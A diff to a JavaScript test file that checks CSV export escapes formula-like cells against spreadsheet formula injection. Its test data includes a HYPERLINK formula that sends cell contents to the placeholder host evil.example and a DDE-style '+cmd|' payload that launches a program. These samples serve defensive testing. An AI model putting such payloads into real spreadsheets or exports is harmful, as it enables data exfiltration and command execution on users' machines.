@@ -38,14 +38,15 @@ ok(!mdInline("\u00020\u0002 [a](https://a.example/)").startsWith("<a"), "ISA-01 
 
 // ISA-02
 const IMP = require("../js/io/importers.js");
-const csv = IMP.toCSVText([["=HYPERLINK(\"https://evil.example/?d=\"&A2,\"Click\")", "+cmd", "-2+3", "@SUM(A1)", "\tx", "-5", "3.5", "+1", "plain", "@home, @work/meetings"]]);
+const csv = IMP.toCSVText([["=HYPERLINK(\"https://evil.example/?d=\"&A2,\"Click\")", "+cmd|' /C calc'!A0", "=2+3", "@SUM(A1)", "\t=x", "-5", "3.5", "+1", "plain", "@home, @work/meetings", "- buy milk", "+ more"]]);
 const cells = IMP.parseCSV(csv)[0];
-ok(cells[0].startsWith("'=") && cells[1] === "'+cmd" && cells[2] === "'-2+3" && cells[3] === "'@SUM(A1)" && cells[4] === "'\tx", "ISA-02 formula-like cells get a leading ': " + JSON.stringify(cells.slice(0, 5)));
-ok(cells[5] === "-5" && cells[6] === "3.5" && cells[7] === "+1" && cells[8] === "plain" && cells[9] === "@home, @work/meetings", "ISA-02 plain numbers, text and @context lists are written as they are");
+ok(cells[0].startsWith("'=") && cells[1].startsWith("'+cmd") && cells[2] === "'=2+3" && cells[3] === "'@SUM(A1)" && cells[4] === "'\t=x", "ISA-02 formula-like cells get a leading ': " + JSON.stringify(cells.slice(0, 5)));
+ok(cells[5] === "-5" && cells[6] === "3.5" && cells[7] === "+1" && cells[8] === "plain" && cells[9] === "@home, @work/meetings" && cells[10] === "- buy milk" && cells[11] === "+ more", "ISA-02 numbers, text, @context lists and '- item' titles are written as they are");
+ok(IMP.parseCSV(IMP.toCSVText([["=1+1"]], ",", { raw: true }))[0][0] === "=1+1", "ISA-02 raw mode keeps the text exactly (Trellis's own round trip)");
 
 // ISA-03
 const grid = read("js/projects/database-ui.js");
 const at = grid.indexOf('ACT["afd-csv"]');
-ok(at > 0 && /\^\[=\+\\-@\\t\\r\]/.test(grid.slice(at, at + 1200)), "ISA-03 the grid view's CSV export guards formula cells");
+ok(at > 0 && grid.slice(at, at + 1400).includes('/^=/.test(f) || (/^[+\\-@]/.test(f) && /[(|!]/.test(f))'), "ISA-03 the grid view's CSV export guards formula cells");
 
 console.log(`${n} checks passed`);
